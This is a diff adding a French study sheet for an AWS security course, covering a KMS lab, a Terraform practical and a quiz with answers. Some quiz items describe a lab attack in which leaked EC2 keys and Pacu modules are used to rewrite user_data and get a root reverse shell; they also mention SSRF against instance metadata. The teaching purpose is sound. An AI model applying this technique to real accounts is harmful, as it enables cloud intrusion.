+   <li><b>Macie</b> : machine learning + pattern matching pour trouver les données sensibles (PII, finances, clés, identifiants) dans S3 ; alertes sur buckets publics, non chiffrés, partagés ou répliqués.</li></ul>
+   <div class="key"><b>Questions d'examen types</b>Ajouter une couche de sécurité à la connexion console → <b>activer le MFA</b>. Chiffrement au repos exigé → <b>activer le chiffrement côté serveur sur S3</b>.</div>
+  </div>
+ </div>
+</div></section>
+
+<section class="mod band" id="kms"><div class="wrap">
+ <div class="mh"><h2>6. Lab 5.1 : chiffrer au repos avec KMS</h2><span class="tag">7 tâches · d'après tes captures</span></div>
+ <div class="scroll"><table class="stack"><thead><tr><th>Tâche</th><th>Ce qui se passe</th><th>Leçon</th></tr></thead><tbody>
+  <tr><td>1. Créer la clé</td><td>Clé <b>symétrique</b>, alias <code>MyKMSKey</code>, rôle voclabs comme administrateur et utilisateur de la clé.</td><td>La key policy sépare qui administre et qui utilise.</td></tr>
+  <tr><td>2. Objet chiffré</td><td>Bucket en SSE-S3 par défaut ; upload de <code>clock</code> en <b>SSE-KMS</b> avec MyKMSKey.</td><td>Le chiffrement peut être choisi objet par objet.</td></tr>
+  <tr><td>3. Accès public</td><td>URL publique → AccessDenied. On décoche Block Public Access, on active les ACL, on rend l'objet public → <b>InvalidArgument</b> : SSE-KMS exige <b>Signature V4</b>.</td><td>Un objet SSE-KMS ne se lit jamais en anonyme.</td></tr>
+  <tr><td>4. Accès signé</td><td>Ouverture depuis la console (requête SigV4) → OK.</td><td>Il faut une identité qui a <code>kms:Decrypt</code>.</td></tr>
+  <tr><td>5. CloudTrail</td><td>Upload → <code>GenerateDataKey</code> ; lecture → <code>Decrypt</code>.</td><td>Tout usage de la clé est tracé.</td></tr>
+  <tr><td>6. Volume racine EBS</td><td>Volume non chiffré → <b>snapshot</b> → nouveau volume <b>chiffré</b> avec MyKMSKey → détacher l'ancien → attacher le nouveau en <code>/dev/xvda</code>.</td><td>On ne chiffre pas un volume existant sur place : on passe par un snapshot.</td></tr>
+  <tr><td>7. Désactiver la clé</td><td>L'instance ne démarre plus (clé KMS inaccessible), S3 renvoie <code>KMS.DisabledException</code>, CloudTrail montre <code>DisableKey</code> puis <code>CreateGrant</code> en échec. Clé réactivée → instance running.</td><td>Désactiver la clé rend les données illisibles : levier de contrôle (et de risque).</td></tr>
+ </tbody></table></div>
+ <div class="key"><b>Chiffrement d'enveloppe en une phrase</b>KMS génère une clé de données (claire + chiffrée) ; S3 chiffre l'objet avec la clé claire, puis la jette et garde la version chiffrée à côté de l'objet ; à la lecture, S3 renvoie cette clé chiffrée à KMS (<code>Decrypt</code>) pour la récupérer en clair.</div>
+</div></section>
+
+<section class="mod band" id="iac"><div class="wrap">
+ <div class="mh"><h2>7. Infrastructure as Code et TP Terraform</h2><span class="tag">Cours IaC · TP Terraform (bucket S3)</span></div>
+ <div class="grid">
+  <div>
+   <h3>Pourquoi l'IaC</h3>
+   <p>L'infra montée à la main coûte cher, prend du temps et accumule des incohérences dues aux erreurs humaines. L'automatisation standardise et réplique.</p>
+   <ul><li>Principes : reproductibilité, cohérence, répétabilité, <b>jetabilité</b> (« cattle, not pets »), auto-documentation, petits changements incrémentaux, <b>contrôle de version</b>.</li>
+   <li><b>Terraform</b> : multi-cloud, langage <b>HCL</b> (ou JSON), maintient un <b>état</b>, plugins (providers).</li></ul>
+   <div class="scroll"><table class="stack"><thead><tr><th>Commande</th><th>Rôle</th></tr></thead><tbody>
+    <tr><td><code>terraform init</code></td><td>Initialise le dossier, télécharge les providers.</td></tr>
+    <tr><td><code>terraform plan</code></td><td>Compare config, état et réalité ; affiche les changements sans rien appliquer.</td></tr>
+    <tr><td><code>terraform apply</code></td><td>Applique les changements.</td></tr>
+    <tr><td><code>terraform destroy</code></td><td>Détruit ce qui est dans l'état.</td></tr>
+    <tr><td><code>terraform state list</code></td><td>Liste les adresses gérées.</td></tr>
+   </tbody></table></div>
+   <p>Symboles du plan : <code>+</code> création, <code>~</code> modification sur place, <code>-</code> destruction, <code>-/+</code> remplacement.</p>
+  </div>
+  <div>
+   <h3>Ce que le TP montre</h3>
+   <ul><li><b>Étape 1</b> : bucket créé à la main, Terraform ne gère que <code>aws_s3_object.repere</code> → <code>Plan: 1 to add</code>, un seul élément dans l'état, second plan <i>No changes</i>.</li>
+   <li><b>Étape 2</b> : <code>aws_s3_bucket_public_access_block</code> (4 réglages à true) et <code>aws_s3_bucket_versioning</code> configurent un bucket existant via <code>bucket = var.nom_bucket</code>. Le Block Public Access était déjà actif par défaut.</li>
+   <li><b>Étape 3</b> : <code>message.txt</code> écrasé dans la console → deux Version ID, l'ancienne reste téléchargeable. Absent de l'état. L'objet repère a une version <code>null</code> car créé avant le versioning.</li>
+   <li><b>Étape 4, dérive</b> : tag passé à <code>manuel</code> à la main → <code>~ "Environment" = "manuel" -&gt; "atelier"</code>, <code>1 to change</code> sur place. La config fait foi.</li>
+   <li><b>Étape 5, for_each</b> : <code>fiches["incident"]</code>, <code>fiches["reprise"]</code>. Retirer une clé ne détruit que cette instance (avec <code>count</code>, les index se décaleraient).</li>
+   <li><b>Étape 6</b> : <code>3 to destroy</code> ; le bucket et <code>message.txt</code>, hors état, restent.</li></ul>
+<pre><code>resource "aws_s3_object" "fiches" {
+  for_each = var.consignes
+  bucket   = var.nom_bucket
+  key      = "consignes/${each.key}.txt"
+  content  = each.value
+}</code></pre>
+   <div class="key"><b>Sécurité de l'IaC</b>Le <code>.gitignore</code> exclut <code>.terraform/</code>, <code>*.tfstate</code>, <code>*.tfplan</code>, <code>.env</code>, <code>credentials</code> : l'état peut contenir des valeurs sensibles et les identifiants ne doivent jamais être commités (cf. clés fuitées du chapitre 3).</div>
+  </div>
+ </div>
+</div></section>
+
+<section class="band" id="qcm"><div class="wrap">
+ <div class="mh"><h2>QCM d'entraînement</h2><span class="tag">Options mélangées à chaque partie · explication après chaque réponse</span></div>
+ <div class="ctl" id="chips" role="group" aria-label="Chapitres"></div>
+ <div class="ctl">
+  <label for="cnt">Nombre de questions</label>
+  <select id="cnt"><option value="10">10</option><option value="20" selected>20 (examen)</option><option value="40">40</option><option value="999">Toutes</option></select>
+  <button class="go" id="start" type="button">Commencer</button>
+ </div>
+ <div id="zone"></div>
+</div></section>
+</main>
+<footer>Fiche construite à partir du dossier Secops_eng : PDF de cours, comptes rendus de labs et TP Terraform.</footer>
+
+<script>
+{
+const CH={net:'Réseau VPC',acc:'Accès distant',off:'Attaque clés fuitées',iam:'IAM',data:'Données',kms:'Lab KMS',iac:'Terraform / IaC'};
+// o[0] est toujours la bonne réponse ; les options sont mélangées à l'affichage.
+const Q=[
+{c:'net',q:'Lequel de ces filtres est stateless ?',o:['La Network ACL','Le Security Group','Les deux','Aucun des deux'],e:'La NACL ne garde pas l\'état des connexions : il faut autoriser explicitement le trafic retour. Le SG est stateful.'},
+{c:'net',q:'Pourquoi ouvrir TCP 1024-65535 en entrée sur la NACL publique ?',o:['Les réponses reviennent sur le port éphémère du client et la NACL est stateless','Pour autoriser les bases de données','Parce que SSH utilise ces ports','Pour permettre le ping'],e:'Sans cette règle, les réponses aux connexions sortantes (et au NAT GW) sont rejetées.'},
+{c:'net',q:'Pourquoi n\'a-t-on pas besoin d\'ouvrir 1024-65535 dans le Security Group ?',o:['Le SG est stateful : la réponse à un flux autorisé repasse automatiquement','Le SG autorise tout par défaut','Ces ports sont réservés par AWS','Le SG ne filtre que l\'UDP'],e:'Un SG suit les connexions : le retour d\'un flux sortant autorisé est accepté.'},
+{c:'net',q:'Quelles règles peut-on écrire dans un Security Group ?',o:['Uniquement des ALLOW','Uniquement des DENY','ALLOW et DENY','ALLOW, DENY et LOG'],e:'Un SG ne contient que des autorisations ; tout le reste est refusé implicitement.'},
+{c:'net',q:'Comment une NACL évalue-t-elle ses règles ?',o:['Par numéro croissant, la première qui correspond décide','Toutes les règles avant de décider','Les DENY d\'abord, puis les ALLOW','Au hasard'],e:'C\'est le SG qui évalue toutes les règles ; la NACL s\'arrête à la première correspondance.'},
+{c:'net',q:'À quel niveau s\'applique une NACL ?',o:['Au subnet','À l\'instance','Au VPC entier uniquement','À la région'],e:'NACL = subnet, SG = instance (interface réseau).'},
+{c:'net',q:'Dans un VPC 10.1.0.0/16, quelle est l\'adresse du résolveur DNS Amazon ?',o:['10.1.0.2','10.1.0.1','8.8.8.8','169.254.169.254'],e:'Route 53 Resolver est à la base du VPC + 2. La VM l\'interroge via le stub local 127.0.0.53.'},
+{c:'net',q:'Depuis la VM privée, ping 8.8.8.8 échoue alors que curl fonctionne. Pourquoi ?',o:['La NACL privée n\'autorise pas l\'ICMP entrant','Le NAT GW bloque tous les paquets','Le DNS ne répond pas','La VM n\'a pas de route par défaut'],e:'Les réponses ICMP sont rejetées par la NACL (stateless). Le HTTP revient sur 1024-65535, autorisé.'},
+{c:'net',q:'Que renvoie curl ifconfig.me depuis la VM privée ?',o:['L\'Elastic IP du NAT Gateway','L\'IP privée de la VM','L\'IP publique du bastion','Rien, la VM n\'a pas Internet'],e:'Le trafic sort par le NAT GW, qui traduit l\'adresse source vers son EIP.'},
+{c:'net',q:'Dans quel subnet place-t-on le NAT Gateway ?',o:['Le subnet public','Le subnet privé','N\'importe lequel','Hors du VPC'],e:'Le NAT GW doit lui-même joindre Internet via l\'IGW, donc il vit dans le subnet public.'},
+{c:'net',q:'Quelle route rend un subnet « public » ?',o:['0.0.0.0/0 vers l\'Internet Gateway','0.0.0.0/0 vers le NAT Gateway','10.1.0.0/16 vers local','Aucune, c\'est le SG qui décide'],e:'Le subnet privé a 0.0.0.0/0 vers le NAT GW.'},
+{c:'net',q:'Une Elastic IP désassociée…',o:['reste allouée au compte jusqu\'à son release explicite','est libérée automatiquement','change d\'adresse','est supprimée au bout de 24 h'],e:'Il faut la libérer (release) pour qu\'elle quitte le compte.'},
+{c:'net',q:'Quelle passerelle sert au trafic IPv6 sortant uniquement ?',o:['Egress-only Internet Gateway','NAT Gateway','VPC Peering','Gateway Endpoint'],e:'C\'est l\'équivalent du NAT pour IPv6.'},
+{c:'net',q:'Quelle pratique de tagging est déconseillée ?',o:['Mettre des données personnelles dans les tags','Utiliser un format standard sensible à la casse','Avoir trop de tags plutôt que pas assez','Imposer des tag policies via Organizations'],e:'Les tags ne doivent jamais contenir de PII ni d\'information confidentielle.'},
+{c:'net',q:'Quel est l\'intérêt de chaîner des Security Groups (SG Web, SG DB) ?',o:['Regrouper les règles par rôle de serveur et simplifier les audits','Chiffrer le trafic entre serveurs','Remplacer les NACL','Réduire la facture'],e:'On crée des objets plus simples partagés par tous les serveurs d\'un même rôle.'},
+{c:'net',q:'Dans le modèle de responsabilité partagée, qui gère la configuration des Security Groups ?',o:['Le client','AWS','Les deux à parts égales','Le fournisseur d\'accès Internet'],e:'AWS sécurise le cloud lui-même ; le client sécurise ce qu\'il y configure.'},
+{c:'acc',q:'Qu\'est-ce qu\'un bastion host ?',o:['Une machine exposée à Internet mais durcie, servant de point d\'entrée','Un pare-feu matériel AWS','Une base de données protégée','Un VPN managé'],e:'On retire services, programmes, protocoles et ports inutiles (images CIS durcies).'},
+{c:'acc',q:'Pourquoi ne pas stocker les clés SSH privées sur le bastion ?',o:['Qui compromet le bastion récupère les clés de tout le monde','Le bastion n\'a pas de disque','SSH l\'interdit','Les clés expirent sur le bastion'],e:'Une clé est personnelle ; on utilise plutôt l\'agent forwarding ou ProxyCommand.'},
+{c:'acc',q:'Avec le SSH agent forwarding, où reste la clé privée ?',o:['Sur le poste de l\'administrateur','Sur le bastion','Sur le serveur cible','Dans AWS KMS'],e:'Le challenge de la cible est relayé jusqu\'à l\'agent local, qui signe sans exporter la clé.'},
+{c:'acc',q:'Que fait l\'option ProxyCommand="ssh … -W %h:%p ec2-user@BASTION" ?',o:['Elle relaie la connexion TCP vers la cible à travers le bastion','Elle copie la clé sur le bastion','Elle ouvre un tunnel VPN','Elle désactive l\'authentification'],e:'-W transfère l\'entrée/sortie vers hôte:port ; la clé reste sur ton poste.'},
+{c:'acc',q:'Lequel n\'est PAS un risque du port 22 ouvert à 0.0.0.0/0 ?',o:['Le chiffrement du disque','Le brute force','Le scan par des bots','L\'exploitation d\'une faille SSH'],e:'Une réussite donne un point d\'appui dans le VPC.'},
+{c:'acc',q:'Pourquoi limiter le trafic sortant (egress) ?',o:['Empêcher exfiltration, contact avec un C2 et téléchargement de malware','Accélérer le réseau','Réduire les logs','Parce que AWS l\'impose'],e:'On ne garde que le nécessaire, par exemple 80/443 et DNS.'},
+{c:'acc',q:'Quel service permet d\'administrer une instance sans ouvrir le port 22 ?',o:['SSM Session Manager','Amazon Macie','AWS Organizations','Amazon Cognito'],e:'Session Manager passe par l\'agent SSM, sans SSH exposé.'},
+{c:'acc',q:'À quoi servent les VPC Flow Logs ?',o:['Monitoring, forensics, analyse sécurité temps réel et optimisation des coûts','Chiffrer le trafic du VPC','Bloquer les attaques SSH','Remplacer CloudTrail'],e:'Ils enregistrent des flux réseau (métadonnées), ils ne bloquent rien.'},
+{c:'acc',q:'Dans le lab, où ont été envoyés les Flow Logs ?',o:['Dans un bucket S3','Dans une table DynamoDB','Sur le bastion','Dans Secrets Manager'],e:'Tout le trafic, agrégation 1 minute, vers un nouveau bucket S3.'},
+{c:'off',q:'Quelle configuration a été abusée pour obtenir un shell sur la DB ?',o:['Le user_data de l\'instance','La clé SSH vockey','Le mot de passe MySQL','La NACL privée'],e:'Le script user_data s\'exécute au démarrage ; l\'attaquant le remplace via l\'API EC2.'},
+{c:'off',q:'Avec quels privilèges s\'exécute le reverse shell ?',o:['root','ec2-user','mysql','nobody'],e:'user_data tourne en root au boot : uid=0(root).'},
+{c:'off',q:'Fallait-il une clé SSH pour compromettre la DB ?',o:['Non, les clés API suffisaient','Oui, la clé du bastion','Oui, la clé de la DB','Oui, et un accès console'],e:'Tout passe par l\'API EC2 : stop, modification du user_data, start.'},
+{c:'off',q:'Quelles permissions suffisent pour cette attaque ?',o:['ec2:StopInstances, ec2:StartInstances, ec2:ModifyInstanceAttribute','s3:GetObject','iam:ListUsers','kms:Decrypt'],e:'D\'où l\'alerte CloudTrail sur ModifyInstanceAttribute.'},
+{c:'off',q:'Quel module Pacu sert à énumérer les instances ?',o:['ec2__enum','ec2__startup_shell_script','iam__enum_users','s3__download'],e:'run ec2__enum --regions us-east-1, puis « data EC2 » pour voir le résultat.'},
+{c:'off',q:'Quel module Pacu injecte le reverse shell ?',o:['ec2__startup_shell_script','ec2__enum','lambda__backdoor','iam__privesc_scan'],e:'Il arrête l\'instance, change le user_data et la redémarre.'},
+{c:'off',q:'Pourquoi IMDSv2 empêche-t-il le vol d\'identifiants par SSRF ?',o:['Il faut un PUT pour obtenir un jeton, puis le passer en en-tête','Il chiffre les métadonnées avec KMS','Il change l\'adresse du service','Il exige le MFA'],e:'Un simple GET sur 169.254.169.254 ne suffit plus ; IMDSv1 renvoie 401 une fois IMDSv2 imposé.'},
+{c:'off',q:'Quelle est l\'adresse du service de métadonnées d\'instance ?',o:['169.254.169.254','10.1.0.2','127.0.0.53','192.168.0.1'],e:'Adresse link-local accessible depuis l\'instance.'},
+{c:'off',q:'Pourquoi bloquer l\'egress arrête le reverse shell même si le user_data est modifié ?',o:['Le shell doit ouvrir une connexion sortante vers l\'attaquant','Le user_data ne s\'exécute plus','La NACL supprime le script','L\'instance ne démarre plus'],e:'Le payload s\'exécute mais la connexion n\'aboutit pas (timeout).'},
+{c:'off',q:'Quelle est la cause racine de la compromission ?',o:['Une clé longue durée avec des droits EC2 bien trop larges','Une NACL mal configurée','L\'absence de chiffrement EBS','Un bucket public'],e:'Corrections : moindre privilège, identifiants STS courts, alertes CloudTrail.'},
+{c:'off',q:'Quels outils récupèrent automatiquement les secrets commités sur GitHub ?',o:['trufflehog et gitleaks','nmap et ncat','Terraform et Pacu','Macie et Cognito'],e:'Les clés poussées dans un dépôt public sont récoltées en quelques minutes.'},
+{c:'iam',q:'Quelle est la différence entre authentification et autorisation ?',o:['Authentification = qui fait la demande ; autorisation = ce qu\'il a le droit de faire','C\'est la même chose','Authentification = ce qu\'il peut faire ; autorisation = qui il est','Autorisation = mot de passe ; authentification = politique'],e:'IAM authentifie le principal, puis évalue les politiques.'},
+{c:'iam',q:'Comment IAM appelle-t-il une personne ou application qui fait une requête ?',o:['Un principal','Une ressource','Un endpoint','Une ARN'],e:'Le principal utilise le root user, un utilisateur IAM ou un rôle.'},
+{c:'iam',q:'Qu\'est-ce qui caractérise un rôle IAM ?',o:['Il fournit des identifiants temporaires émis par STS','Il est lié à une seule personne','Il a un mot de passe permanent','Il ne peut pas être utilisé par un service AWS'],e:'Personne, application ou service peut l\'endosser, souvent pour déléguer un accès.'},
+{c:'iam',q:'Quelle est la bonne pratique pour attribuer des permissions ?',o:['Attacher les politiques aux groupes et y placer les utilisateurs','Attacher des politiques inline à chaque utilisateur','Donner AdministratorAccess puis restreindre','Utiliser le root user'],e:'Plus simple à gérer et à auditer, avec le moindre privilège.'},
+{c:'iam',q:'Quels identifiants pour un accès programmatique (CLI, SDK) ?',o:['Access key ID + secret access key','Login + mot de passe','Clé SSH','Certificat ACM'],e:'Login et mot de passe servent à la console.'},
+{c:'iam',q:'Une politique autorise s3:*, une autre refuse explicitement s3:DeleteObject. Résultat pour DeleteObject ?',o:['Refusé','Autorisé','Dépend de l\'ordre des politiques','Autorisé si l\'utilisateur a le MFA'],e:'Un Deny explicite l\'emporte toujours sur un Allow.'},
+{c:'iam',q:'Que se passe-t-il pour une action qu\'aucune politique ne mentionne ?',o:['Elle est refusée (deny implicite)','Elle est autorisée','Elle demande une confirmation','Elle est journalisée et autorisée'],e:'Refus par défaut : c\'est pourquoi devuser ne pouvait pas uploader.'},
+{c:'iam',q:'Quel élément est propre à une politique basée sur la ressource ?',o:['Le champ Principal','Le champ Effect','Le champ Action','Le champ Version'],e:'La bucket policy dit qui (Principal) peut agir sur cette ressource.'},
+{c:'iam',q:'Quand utiliser une politique inline ?',o:['Pour une relation stricte 1:1 entre une politique et une entité','Pour la réutiliser sur plusieurs groupes','Pour bénéficier du versioning et du rollback','Pour définir une SCP'],e:'Les politiques managées sont réutilisables, versionnées et centralisées.'},
+{c:'iam',q:'La permissions boundary d\'un utilisateur autorise s3:*, cloudwatch:*, ec2:*. On lui attache une politique Allow iam:CreateUser. Peut-il créer un utilisateur ?',o:['Non, la boundary plafonne ses droits','Oui, la politique l\'autorise','Oui, si le MFA est actif','Seulement en CLI'],e:'Les droits effectifs sont l\'intersection de la boundary et des politiques.'},
+{c:'iam',q:'Que fait un Deny sur dynamodb:* et s3:* avec NotResource listant une table et deux buckets ?',o:['Interdit ces actions sur toutes les ressources sauf celles listées','Interdit ces actions uniquement sur les ressources listées','Autorise tout sur les ressources listées','N\'a aucun effet'],e:'NotResource inverse la portée : le refus vise tout le reste.'},
+{c:'iam',q:'Quel mécanisme d\'AWS Organizations contrôle les API autorisées sur des comptes membres ?',o:['Les Service Control Policies (SCP)','Les bucket policies','Les NACL','Les key policies KMS'],e:'Exemple du cours : Deny organizations:LeaveOrganization.'},
+{c:'iam',q:'Quel service gère l\'inscription et la connexion des utilisateurs d\'une appli mobile, avec Google ou Apple ?',o:['Amazon Cognito','AWS Directory Service','AWS Organizations','IAM Access Analyzer'],e:'User pools pour l\'annuaire, identity pools pour la fédération.'},
+{c:'iam',q:'Quel service étend un Active Directory on-premise vers AWS ?',o:['AWS Directory Service (Managed Microsoft AD)','Amazon Cognito','AWS SSO','Amazon Macie'],e:'Il permet le SSO AD vers les applis AWS.'},
+{c:'iam',q:'Dans une requête IAM, que regroupent les « données d\'environnement » ?',o:['IP source, user agent, SSL activé, heure','Nom du bucket et clé de l\'objet','Politiques attachées','Région et AZ'],e:'Elles servent dans les conditions des politiques.'},
+{c:'iam',q:'Comment ajouter une couche de sécurité à la connexion console d\'un utilisateur ?',o:['Activer le MFA','Activer CloudTrail','Auditer les rôles IAM','Utiliser Amazon Cloud Directory'],e:'Question type d\'examen AWS Academy : mot-clé « couche de sécurité supplémentaire au login ».'},
+{c:'iam',q:'Lab 3.1 : devuser crée un bucket mais ne peut pas y uploader. Pourquoi ?',o:['Sa politique a s3:CreateBucket mais pas s3:PutObject','Le bucket est chiffré','Le Block Public Access l\'interdit','Il n\'a pas le MFA'],e:'Refus implicite pour toute action non listée.'},
+{c:'iam',q:'Lab 3.1 : après le switch role vers BucketsAccessRole, iam:ListGroups est refusé. Pourquoi ?',o:['Les droits du rôle remplacent ceux de l\'utilisateur pendant la session','Le rôle est cassé','IAM est en panne','devuser a été supprimé du groupe'],e:'Les permissions ne s\'additionnent pas : on n\'a que celles du rôle.'},
+{c:'iam',q:'Lab 3.1 : aucune politique du rôle ne cite bucket2, et pourtant l\'upload y réussit. Pourquoi ?',o:['La bucket policy de bucket2 autorise ce rôle comme Principal','Le bucket2 est public','Le rôle a AdministratorAccess','S3 ignore les politiques sur les uploads'],e:'Allow si une politique, identité OU ressource, autorise et qu\'aucune ne refuse.'},
+{c:'iam',q:'Qu\'est-ce qui détermine qui peut endosser un rôle ?',o:['Sa relation d\'approbation (trust policy)','Sa permissions policy','Le groupe de l\'utilisateur seulement','La région'],e:'Il faut aussi sts:AssumeRole côté utilisateur (DeveloperGroupPolicy).'},
+{c:'iam',q:'Challenge du lab 3.1 : quel rôle permet d\'écrire dans bucket3 ?',o:['OtherBucketAccessRole','BucketsAccessRole','DeveloperGroup','voclabs'],e:'La bucket policy de bucket3, lue grâce à s3:GetBucketPolicy, ne cite que ce rôle.'},
+{c:'iam',q:'Comment une bucket policy donne-t-elle accès au compte 111122223333 ?',o:['"Principal": {"AWS": "111122223333"}','"Resource": "111122223333"','"Action": "account:111122223333"','"Condition": {"Account": "111122223333"}'],e:'C\'est l\'exemple de politique cross-account basée sur la ressource.'},
+{c:'data',q:'Par défaut, les données stockées dans S3 sont…',o:['privées, accès avec identifiants AWS','publiques en lecture','chiffrées avec SSE-C','accessibles à tout le compte sans politique'],e:'On affine ensuite avec bucket policies et chiffrement.'},
+{c:'data',q:'Quel réglage Block Public Access ignore toutes les ACL publiques, même existantes ?',o:['IgnorePublicAcls','BlockPublicAcls','BlockPublicPolicy','RestrictPublicBuckets'],e:'BlockPublicAcls ne bloque que les nouvelles ACL publiques.'},
+{c:'data',q:'Quel réglage bloque l\'accès public et cross-account via une bucket policy publique ?',o:['RestrictPublicBuckets','IgnorePublicAcls','BlockPublicAcls','BlockPublicPolicy'],e:'BlockPublicPolicy, lui, empêche d\'ajouter une nouvelle policy publique.'},
+{c:'data',q:'Une fois le versioning S3 activé…',o:['on peut seulement le suspendre','on peut le désactiver à tout moment','il supprime les anciennes versions après 30 jours','il chiffre les objets'],e:'Il protège de l\'écrasement et de la suppression (delete marker).'},
+{c:'data',q:'Quelle condition est nécessaire pour utiliser S3 Object Lock ?',o:['Un bucket versionné','Un bucket public','SSE-C','Une NACL dédiée'],e:'Object Lock applique le modèle WORM sur des versions d\'objet.'},
+{c:'data',q:'En mode Compliance d\'Object Lock…',o:['personne, même root, ne peut supprimer la version avant l\'échéance','un utilisateur avec une permission spéciale peut contourner','l\'objet est supprimé à l\'échéance','seul AWS peut le modifier'],e:'C\'est le mode Governance qui permet un contournement avec permission.'},
+{c:'data',q:'Qu\'est-ce que le chiffrement côté client (CSE) ?',o:['L\'appli chiffre avant l\'envoi, les clés restent chez toi','AWS chiffre après réception','S3 chiffre avec ses propres clés','KMS chiffre en transit'],e:'Avec le SSE, AWS chiffre pour toi, de façon transparente.'},
+{c:'data',q:'Avec SSE-C…',o:['tu fournis la clé et S3 ne la stocke pas','AWS gère entièrement les clés','la clé est dans KMS','la clé est dans Secrets Manager'],e:'Il faut renvoyer la même clé à chaque lecture.'},
+{c:'data',q:'Quel type de SSE utilise une clé d\'enveloppe gérée via KMS ?',o:['SSE-KMS','SSE-S3','SSE-C','CSE'],e:'L\'usage de la clé est tracé dans CloudTrail.'},
+{c:'data',q:'Sur quoi KMS s\'appuie-t-il pour protéger les clés ?',o:['Des modules matériels de sécurité (HSM)','Des tags','Des NACL','Le versioning S3'],e:'KMS crée, gère et contrôle l\'usage des clés.'},
+{c:'data',q:'Cas Bob : identité Put Allow sur bucket X, bucket policy X Put Deny. Bob peut-il faire PUT ?',o:['Non','Oui','Seulement avec MFA','Seulement depuis la console'],e:'Le Deny explicite de la bucket policy l\'emporte.'},
+{c:'data',q:'Cas Bob : son identité n\'a que List sur bucket Y, la bucket policy Y lui accorde Get. Peut-il faire GET ?',o:['Oui','Non','Seulement en lecture de métadonnées','Non, l\'identité ne le permet pas'],e:'Un Allow dans la politique de ressource suffit en l\'absence de Deny.'},
+{c:'data',q:'Comment limiter l\'accès à un bucket au trafic venant de ton VPC ?',o:['Un VPC endpoint','Un NAT Gateway','Une Elastic IP','Amazon Macie'],e:'Recommandé pour protéger les données en transit.'},
+{c:'data',q:'Laquelle n\'est PAS une bonne pratique SSH du module 5 ?',o:['Laisser l\'authentification par mot de passe active','Interdire le login root','Utiliser une paire de clés pour chaque utilisateur','Utiliser le tunneling'],e:'Il faut désactiver l\'authentification par mot de passe.'},
+{c:'data',q:'Pour RDP, quelle recommandation ?',o:['Un certificat X.509 de confiance plutôt que l\'autosigné','Désactiver TLS','Ouvrir 3389 à tous','Utiliser le même mot de passe partout'],e:'RDP établit une connexion TLS ; le certificat par défaut est autosigné.'},
+{c:'data',q:'Quel avantage clé d\'AWS Certificate Manager ?',o:['Renouvellement automatique des certificats','Détection de PII','Rotation des mots de passe RDS','Chiffrement des volumes EBS'],e:'ACM gère certificats publics et privés ; ACM Private CA gère une CA privée.'},
+{c:'data',q:'Quels paramètres limitent une URL présignée S3 ?',o:['Bucket, clé de l\'objet, durée d\'expiration','Région, AZ, VPC','IP source, port, protocole','Utilisateur, groupe, rôle'],e:'Elle donne un accès temporaire à un objet précis.'},
+{c:'data',q:'Comment Secrets Manager fait-il la rotation des secrets ?',o:['Avec une fonction Lambda (intégrée pour RDS, personnalisée sinon)','Avec une NACL','Manuellement uniquement','Avec Macie'],e:'Rotation sans casser les applications, et audit du cycle de vie.'},
+{c:'data',q:'Quel service découvre des données sensibles (PII) dans S3 ?',o:['Amazon Macie','AWS KMS','Amazon Cognito','AWS ACM'],e:'Machine learning et pattern matching ; alertes sur buckets publics ou non chiffrés.'},
+{c:'data',q:'Une entreprise exige le chiffrement au repos des données dans AWS. Quelle approche ?',o:['Activer le chiffrement côté serveur sur S3','Utiliser le versioning et MFA Delete','Utiliser des instances EBS-optimized','Chiffrer l\'instance store avec KMS'],e:'Question type : mots-clés « données stockées » et « chiffrement au repos ».'},
+{c:'data',q:'Comment s\'assurer que tous les objets d\'un bucket sont chiffrés ?',o:['Activer le chiffrement par défaut du bucket','Activer Block Public Access','Activer Object Lock','Créer un VPC endpoint'],e:'On peut aussi imposer le chiffrement à chaque PUT.'},
+{c:'kms',q:'Lab 5.1 : l\'objet SSE-KMS est rendu public par ACL. Que renvoie l\'URL publique ?',o:['InvalidArgument : SSE-KMS exige Signature Version 4','Le fichier en clair','Le fichier chiffré','404 Not Found'],e:'Un objet SSE-KMS ne peut pas être lu en anonyme : il faut une requête signée.'},
+{c:'kms',q:'Quel événement CloudTrail apparaît à l\'upload d\'un objet SSE-KMS ?',o:['GenerateDataKey','Decrypt','DisableKey','CreateBucket'],e:'S3 demande une clé de données à KMS pour chiffrer l\'objet.'},
+{c:'kms',q:'Quel événement CloudTrail apparaît à la lecture d\'un objet SSE-KMS ?',o:['Decrypt','GenerateDataKey','Encrypt','PutObject'],e:'S3 envoie la clé de données chiffrée à KMS pour la récupérer en clair.'},
+{c:'kms',q:'Comment chiffrer le volume racine d\'une instance existante ?',o:['Snapshot, nouveau volume chiffré, détacher l\'ancien, attacher le nouveau en /dev/xvda','Cocher « chiffrer » sur le volume en place','Activer SSE-S3','Redémarrer avec IMDSv2'],e:'Un volume EBS ne se chiffre pas sur place.'},
+{c:'kms',q:'Que se passe-t-il quand on désactive la clé KMS du volume racine ?',o:['L\'instance ne démarre plus','Rien, le volume reste lisible','Le volume est supprimé','La clé est recréée automatiquement'],e:'Au démarrage, CloudTrail montre un CreateGrant en échec (DisabledException).'},
+{c:'kms',q:'Après désactivation de la clé, que renvoie S3 en lisant l\'objet chiffré ?',o:['KMS.DisabledException','AccessDenied pour cause d\'ACL','Le fichier en clair','InvalidArgument SigV4'],e:'Réactiver la clé suffit à tout rétablir.'},
+{c:'kms',q:'Quel type de clé a été créé dans le lab ?',o:['Symétrique','Asymétrique RSA','HMAC','Clé SSH'],e:'Alias MyKMSKey, voclabs administrateur et utilisateur.'},
+{c:'kms',q:'Avec EBS chiffré, où est stockée la clé de données chiffrée ?',o:['Avec le volume, à côté des données chiffrées','Dans un bucket S3 public','Sur le poste de l\'admin','Dans le user_data'],e:'L\'hyperviseur la fait déchiffrer par KMS, puis la garde en mémoire.'},
+{c:'iac',q:'Que veut dire « cattle, not pets » ?',o:['Les serveurs sont jetables et remplaçables, pas soignés un par un','Il faut nommer chaque serveur','Les serveurs doivent tourner en permanence','Chaque serveur a sa propre config manuelle'],e:'Principe de jetabilité de l\'IaC.'},
+{c:'iac',q:'Que fait terraform plan ?',o:['Il compare config, état et réalité et affiche les changements sans les appliquer','Il applique les changements','Il télécharge les providers','Il supprime l\'infrastructure'],e:'init télécharge, apply applique, destroy détruit.'},
+{c:'iac',q:'Quel langage Terraform utilise-t-il ?',o:['HCL (ou JSON)','YAML uniquement','Python','Bash'],e:'HashiCorp Configuration Language.'},
